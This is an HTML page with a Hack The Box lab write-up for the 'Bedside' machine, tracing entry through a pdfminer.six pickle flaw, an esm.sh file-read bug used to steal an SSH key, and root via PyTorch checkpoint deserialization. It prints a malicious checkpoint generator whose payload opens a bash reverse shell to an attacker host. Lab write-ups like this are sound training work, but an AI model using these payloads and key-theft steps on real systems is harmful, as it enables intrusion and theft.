@@ -1,0 +1,372 @@
+<!DOCTYPE html>
+<html lang="en" class="dark scroll-smooth">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>HTB: Bedside — Writeup | 0xOGH</title>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet" />
+
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script>
+    tailwind.config = {
+      darkMode: 'class',
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['Inter', 'sans-serif'],
+            mono: ['JetBrains Mono', 'monospace']
+          }
+        }
+      }
+    };
+  </script>
+
+  <script src="https://cdn.jsdelivr.net/npm/marked/marked.min.js"></script>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/styles/atom-one-dark.min.css" />
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+
+  <link rel="stylesheet" href="../assets/css/style.css" />
+</head>
+<body class="antialiased selection:bg-emerald-500/30 selection:text-emerald-200 min-h-screen flex flex-col">
+
+  <!-- Image Lightbox Modal -->
+  <div id="image-lightbox" onclick="closeLightbox()" class="fixed inset-0 z-50 hidden bg-black/90 backdrop-blur-sm flex items-center justify-center p-4 cursor-zoom-out">
+    <img id="lightbox-img" src="" alt="Screenshot" class="max-w-full max-h-[92vh] rounded-xl border border-slate-700 shadow-2xl" />
+  </div>
+
+  <!-- ===================================================================== -->
+  <!-- NAVIGATION HEADER                                                     -->
+  <!-- ===================================================================== -->
+  <header class="sticky top-0 z-40 border-b border-slate-800/80 bg-[#090d16]/85 backdrop-blur-md">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+      <div class="flex items-center justify-between h-16">
+        <a href="../index.html" class="flex items-center gap-2.5 group">
+          <div class="w-9 h-9 rounded-lg bg-emerald-500/10 border border-emerald-500/30 flex items-center justify-center text-emerald-400 font-mono font-bold group-hover:bg-emerald-500/20 transition">
+            &gt;_
+          </div>
+          <div>
+            <span class="font-mono font-bold text-slate-100 tracking-tight text-base sm:text-lg">0xOGH</span>
+            <span class="hidden md:inline-block text-xs font-mono text-emerald-400 ml-2 px-2 py-0.5 rounded-full bg-emerald-500/10 border border-emerald-500/20">
+              root@0xOGH:~#
+            </span>
+          </div>
+        </a>
+
+        <nav class="hidden md:flex items-center gap-6 text-sm font-medium text-slate-300">
+          <a href="../index.html#skills" class="hover:text-emerald-400 transition">Skills &amp; Arsenal</a>
+          <a href="../writeups.html" class="text-emerald-400 font-semibold transition flex items-center gap-1.5">
+            Writeups
+            <span id="nav-writeup-count" class="text-[11px] font-mono px-1.5 py-0.2 bg-emerald-500/15 text-emerald-400 border border-emerald-500/30 rounded-md">0</span>
+          </a>
+          <a href="../index.html#blog" class="hover:text-cyan-400 transition flex items-center gap-1.5">
+            Blog &amp; Research
+            <span id="nav-blog-count" class="text-[11px] font-mono px-1.5 py-0.2 bg-slate-800 text-cyan-400 rounded-md">0</span>
+          </a>
+          <a href="../index.html#contact" class="hover:text-emerald-400 transition">Contact</a>
+        </nav>
+
+        <button id="mobile-menu-btn" onclick="toggleMobileMenu()" class="md:hidden p-2 rounded-lg text-slate-300 hover:bg-slate-800 border border-slate-800" aria-label="Toggle Menu">
+          <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 6h16M4 12h16M4 18h16"/></svg>
+        </button>
+      </div>
+
+      <div id="mobile-menu" class="hidden md:hidden pb-4 pt-2 border-t border-slate-800/80 space-y-2">
+        <a href="../index.html#skills" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Skills &amp; Arsenal</a>
+        <a href="../writeups.html" class="block px-3 py-2 rounded-lg text-sm text-emerald-400 font-semibold bg-slate-900">CTF &amp; Lab Writeups</a>
+        <a href="../index.html#blog" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Security Blog</a>
+        <a href="../index.html#contact" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Contact &amp; Socials</a>
+      </div>
+    </div>
+  </header>
+
+  <!-- ===================================================================== -->
+  <!-- WRITEUP ARTICLE CONTAINER                                             -->
+  <!-- ===================================================================== -->
+  <main class="flex-1 py-10 sm:py-14">
+    <div class="max-w-4xl mx-auto px-4 sm:px-6 lg:px-8">
+
+      <!-- Top Back Link -->
+      <div class="mb-6 flex items-center justify-between">
+        <a href="../writeups.html" class="inline-flex items-center gap-2 text-xs font-mono text-slate-400 hover:text-emerald-400 transition">
+          <span>&larr; Back to All Writeups</span>
+        </a>
+        <span class="text-xs font-mono text-slate-500">Click any screenshot to zoom</span>
+      </div>
+
+      <article class="rounded-2xl bg-[#0f172a]/90 border border-slate-800 shadow-2xl overflow-hidden">
+        <!-- Article Header -->
+        <div class="px-6 sm:px-10 pt-8 pb-6 border-b border-slate-800/80 bg-slate-900/40">
+          <div class="flex flex-wrap items-center gap-2.5 mb-4">
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono font-semibold bg-lime-500/10 text-lime-400 border border-lime-500/30">
+              Hack The Box
+            </span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono font-semibold bg-slate-800 text-amber-400">
+              ● Medium
+            </span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-cyan-400 border border-slate-800">
+              Linux
+            </span>
+          </div>
+
+          <h1 class="text-2xl sm:text-4xl font-extrabold text-white leading-tight">
+            Bedside &ndash; (HackTheBox)
+          </h1>
+
+          <div class="flex flex-wrap items-center gap-3 mt-4 text-xs font-mono text-slate-400">
+            <span>2026-12-09</span>
+            <span>•</span>
+            <span>9 min read</span>
+            <span>•</span>
+            <span>Author: 0xOGH</span>
+          </div>
+
+          <div class="flex flex-wrap gap-2 mt-4">
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#Linux</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#CVE-2025-64512</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#pdfminer.six</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#esm.sh-LFI</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#PyTorch-Deserialization</span>
+          </div>
+        </div>
+
+        <!-- Rendered Markdown Body -->
+        <div id="article-content" class="px-6 sm:px-10 py-8 markdown-body">
+          <!-- Populated automatically from #post-markdown below -->
+        </div>
+      </article>
+
+      <!-- Bottom Navigation -->
+      <div class="mt-8 flex items-center justify-between">
+        <a href="../writeups.html" class="px-4 py-2.5 rounded-xl text-xs font-mono bg-slate-900 border border-slate-800 text-slate-300 hover:border-emerald-500/50 hover:text-emerald-400 transition">
+          &larr; All Writeups
+        </a>
+        <a href="#top" onclick="window.scrollTo({top:0,behavior:'smooth'});return false;" class="px-4 py-2.5 rounded-xl text-xs font-mono bg-slate-900 border border-slate-800 text-slate-300 hover:border-cyan-500/50 hover:text-cyan-400 transition">
+          &uarr; Back to Top
+        </a>
+      </div>
+
+    </div>
+  </main>
+
+  <footer class="border-t border-slate-800/80 py-8 bg-[#070a11]">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 flex flex-col sm:flex-row items-center justify-between gap-4 text-xs text-slate-500 font-mono">
+      <div>&copy; <span id="year"></span> 0xOGH. Built for Offensive Security &amp; Research.</div>
+      <a href="../writeups.html" class="hover:text-emerald-400 transition">Writeups Archive</a>
+    </div>
+  </footer>
+
+  <!-- ===================================================================== -->
+  <!-- WRITEUP MARKDOWN CONTENT                                              -->
+  <!-- ===================================================================== -->
+  <script type="text/markdown" id="post-markdown">
+![Bedside Machine Banner](bedside/image.png)
+
+In this write-up, I'll walk you through my approach to solving the **Bedside** machine on Hack The Box, covering the enumeration process, initial access, and privilege escalation. I'll explain the techniques and tools I used along the way, including the exploitation of an insecure PyTorch checkpoint deserialization vulnerability to gain root access.
+
+## Let's get started!
+
+As always, I started with an Nmap scan to identify the open ports and running services on the target machine. This helps us understand the attack surface and decide where to focus our enumeration.
+
+```bash
+nmap -sC -sV -Pn <machine-ip>
+```
+
+![Nmap scan results](bedside/image-1.png)
+
+The Nmap scan revealed three open ports: `22` (SSH), `80` (HTTP), and `3000`, which appeared to be filtered.
+
+After adding the target domain to `/etc/hosts`, I accessed the website and started exploring it, but I couldn't find anything particularly interesting.
+
+I also tried directory and file enumeration to discover hidden resources, but nothing useful came up.
+
+```bash
+ffuf -u http://bedside.htb -w wordlist.txt -fs 403 -s
+```
+
+![ffuf directory scan](bedside/image-2.png)
+
+Next, I tried virtual host enumeration using `ffuf` to see if the server hosted any additional subdomains or hidden applications. During this process, I discovered a new virtual host named `research`.
+
+```bash
+ffuf -u http://bedside.htb -H 'Host:FUZZ.bedside.htb' -w wordlist.txt -fc 301 -s
+```
+
+![ffuf virtual host discovery](bedside/image-3.png)
+
+After discovering the `research` virtual host, I added it to `/etc/hosts` and accessed it through the browser. While exploring the application, I found an interesting upload functionality that could be worth investigating further.
+
+![Research vhost upload portal](bedside/image-4.png)
+
+After investigating the upload functionality, I discovered that uploaded files are stored internally in the following directory:
+
+```text
+/var/www/research.bedside.htb/uploads
+```
+
+![Upload directory path discovery](bedside/image-5.png)
+
+I also noticed that the application uses `pdfminer.six` to process uploaded PDF files.
+
+![pdfminer.six usage](bedside/image-6.png)
+
+Interestingly, these files can be accessed directly through the following URL:
+
+`http://research.bedside.htb/uploads/file`
+
+![Direct access to uploaded files](bedside/image-7.png)
+
+This gave me a better understanding of how the application handles and stores uploaded files, so I decided to investigate the PDF processing functionality further.
+
+## Initial Access — CVE-2025-64512 (`pdfminer.six` RCE)
+
+While investigating the PDF processing functionality, I discovered that the scanner used by the application was affected by a known CVE that could lead to Remote Code Execution (RCE). After finding the vulnerability details in the repository, I decided to investigate it further and try to exploit it.
+
+- Exploit Repository: [https://github.com/BardLaudian/CVE-2025-64512](https://github.com/BardLaudian/CVE-2025-64512)
+
+![CVE-2025-64512 repository](bedside/image-8.png)
+
+After downloading the exploit from the repository, I started preparing the malicious files needed to trigger the vulnerability. The goal was to generate **a malicious Pickle** file and a **PDF file** that would trigger its deserialization during processing.
+
+![Preparing malicious Pickle and PDF files](bedside/image-9.png)
+
+Next, I uploaded the malicious Pickle file to the server and then uploaded the trigger PDF to make the application process it. This was intended to trigger the vulnerable deserialization process in `pdfminer.six` and execute our payload.
+
+<div class="img-grid">
+  <img src="bedside/image-10.png" alt="Uploading malicious Pickle file" />
+  <img src="bedside/image-11.png" alt="Uploading trigger PDF file" />
+</div>
+
+After that, I accessed the trigger PDF through the browser to make the application process it and load the malicious Pickle file. At the same time, I started a Netcat listener on port `4444` to catch the incoming reverse shell. After a few seconds, I successfully received a shell from the web server on my attacking machine.
+
+<div class="img-grid">
+  <img src="bedside/image-12.png" alt="Triggering PDF processing" />
+  <img src="bedside/image-13.png" alt="Reverse shell received on Netcat" />
+</div>
+
+## Lateral Movement — `esm.sh` LFI (CVE-2025-59341)
+
+After obtaining the reverse shell, I uploaded LinPEAS to the target machine and prepared to run it to enumerate the system and identify potential privilege escalation opportunities.
+
+![Uploading LinPEAS](bedside/0bbf050d-f01a-47ef-9bcd-5d024099cd03.png)
+
+Next, I granted LinPEAS execution permissions and ran it on the target machine to enumerate the system and identify potential privilege escalation vectors.
+
+![Running LinPEAS](bedside/image-14.png)
+
+After running LinPEAS, I noticed a service responsible for running a port-scanning script located in `/tmp`. I executed the script and found that it returned the same ports identified by our initial Nmap scan: `22`, `80`, and `3000`.
+
+Next, I decided to investigate port `3000` more closely. I used `curl` to access the service and discovered that it was using `esm.sh`.
+
+![Investigating port 3000 esm.sh service](bedside/image-15.png)
+
+After discovering the service, I checked the official security advisory for `esm.sh` and found a Local File Inclusion (LFI) vulnerability that could allow us to read files from the server.
+
+I decided to test the vulnerability using a payload targeting `/etc/passwd` and successfully retrieved the file. This confirmed that the LFI vulnerability was exploitable on the target machine.
+
+- [esm.sh – Local File Inclusion Security Advisory (GHSA-49pv-gwxp-532r)](https://github.com/esm-dev/esm.sh/security/advisories/GHSA-49pv-gwxp-532r)
+- [CVE-2025-59341](https://www.cve.org/CVERecord?id=CVE-2025-59341)
+
+![Confirming esm.sh LFI vulnerability](bedside/image-16.png)
+
+While exploring the files belonging to the `developer` user, I discovered an SSH private key named `id_rsa`.
+
+![Discovering developer SSH private key](bedside/image-17.png)
+
+After retrieving the private key, I copied it to my attacking machine and changed its permissions using `chmod 600` to make it suitable for SSH authentication. Then, I used it to connect to the target as the `developer` user.
+
+![Copying id_rsa key](bedside/image-18.png)
+
+After setting the correct permissions on the private key, I successfully connected to the target machine over SSH as the `developer` user:
+
+```bash
+chmod 600 id_rsa
+ssh -i id_rsa developer@<machine-ip>
+```
+
+![SSH login as developer](bedside/image-19.png)
+
+I was now able to retrieve the user flag:
+
+![User flag retrieved](bedside/image-20.png)
+
+## Privilege Escalation — PyTorch Checkpoint Deserialization
+
+After retrieving the user flag, I moved on to privilege escalation. I started by checking the available sudo permissions using `sudo -l`. I found that the `bedside_trainer` script could be executed with **root privileges**, which looked like a promising path for further investigation.
+
+![sudo -l output showing bedside_trainer](bedside/image-21.png)
+
+---
+
+### Exploitation Steps
+
+1. **Trigger Conditions**: The `bedside_trainer.py` script on Bedside uses `torch.load()` to load the latest checkpoint from `/datastore/checkpoints`. However, before loading the checkpoint, the script checks whether `/datastore/processed/` contains valid images. If the directory is empty, the script exits early without reaching the checkpoint-loading stage.
+2. **Prerequisites**: First, upload a valid PNG image to `/datastore/processed/` (for example, by copying a built-in system icon). Then, ensure that your malicious `.pt` file has the **latest modification time** in `/datastore/checkpoints`.
+3. **Execution Method**: Once the prerequisites are met, execute the following command as the `developer` user:
+
+```bash
+sudo /usr/bin/python3 /opt/trainer/bedside_trainer.py
+```
+
+At this point, `torch.load()` deserializes the malicious payload, causing the embedded command to execute with **root privileges**.
+
+---
+
+Next, I used the provided Python script to generate a malicious `.pt` checkpoint file on the `developer` machine. Then, I uploaded it to the `/datastore/checkpoints` directory using the `datawrangler` user, preparing it to be loaded by the `bedside_trainer` script during execution.
+
+```python
+import torch
+import os
+
+# Define the malicious class
+class Exploit:
+    def __reduce__(self):
+        # Replace the IP and port with your listener address
+        # Using bash reverse shell here; direct command execution also works
+        return (os.system, ("bash -c 'bash -i >& /dev/tcp/10.10.14.XXX/4444 0>&1'",))
+
+# Save as a PyTorch checkpoint format
+# The target trainer typically uses CheckpointLoader or torch.load to load this file
+torch.save({"model": Exploit()}, "malicious_checkpoint.pt")
+```
+
+![Generating malicious PyTorch checkpoint](bedside/image-22.png)
+
+Next, I uploaded the generated `.pt` file to the `/datastore/checkpoints` directory using the `datawrangler` user, preparing it for loading by the `bedside_trainer` script.
+
+<div class="img-grid">
+  <img src="bedside/image-23.png" alt="Uploading malicious checkpoint" />
+  <img src="bedside/image-24.png" alt="Checkpoint placed in /datastore/checkpoints" />
+</div>
+
+Before executing the `bedside_trainer` script, I needed to place a valid image inside the `/datastore/processed/` directory. So, I started searching the target machine for an existing image that I could use to satisfy this requirement and allow the script to reach the checkpoint-loading stage.
+
+```bash
+find /usr/share -name "*.png" 2>/dev/null | head -5
+```
+
+![Finding valid PNG image for /datastore/processed/](bedside/image-25.png)
+
+With the required image in place and our malicious checkpoint ready, I opened a Netcat listener on port `4444`. Then, I executed the `bedside_trainer.py` script using Python. The script loaded our malicious `.pt` file, triggering the payload and establishing a reverse shell with root privileges on my attacking machine.
+
+![Root reverse shell received](bedside/image-26.png)
+
+I was finally able to access the root directory and retrieve the root flag.
+
+![Root flag captured](bedside/image-27.png)
+
+![GG Animation](bedside/YTG.gif)
+
+And that's a wrap! We successfully compromised the Bedside machine, starting with web enumeration, exploiting the PDF processing vulnerability to gain initial access, pivoting via `esm.sh` LFI, and abusing insecure PyTorch checkpoint deserialization to escalate our privileges to root.
+
+I hope you learned something new from this walkthrough. If you have any questions or feedback, feel free to share them.
+
+See you in the next machine!
+  </script>
+
+  <script src="../assets/js/data.js"></script>
+  <script src="../assets/js/main.js"></script>
+</body>
+</html>
